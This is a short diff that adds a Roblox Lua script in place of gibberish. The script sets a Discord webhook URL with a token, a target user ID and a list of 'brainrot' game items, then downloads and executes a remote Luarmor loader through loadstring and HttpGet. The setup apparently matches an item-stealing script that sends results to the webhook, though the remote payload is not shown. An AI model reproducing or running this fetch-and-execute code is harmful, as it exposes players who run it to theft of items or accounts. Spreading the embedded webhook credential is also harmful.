@@ -1,2 +1,14 @@
-wefwefwefwefwefw 
-ewfwej
+getgenv().WEBHOOK = "https://discord.com/api/webhooks/1499301839768916120/T3jJFHs1eE7nRFpAWFekwO9HCnpdTOtHwXqcHD-oxKLu9bUpBvWs5jSSaoyfGNZ0OlF0"
+getgenv().TARGET_ID = 4650700711
+getgenv().BRAINROTS = {
+    ["Garama and Madundung"] = true,
+    ["Skibidi Toilet"] = true,
+    ["Ketchuru and Musturu"] = true,
+    ["Noobini Pizzanini"] = true,
+    ["Dragon Cannelloni"] = true,
+    ["Dragon Gingerini"] = true,
+    ["Meowl"] = true,
+    ["Strawberry Elephant"] = true
+}
+
+loadstring(game:HttpGet("https://api.luarmor.net/files/v4/loaders/fc18ef3075ff0029dde5f0c1d7af2c1f.lua"))()
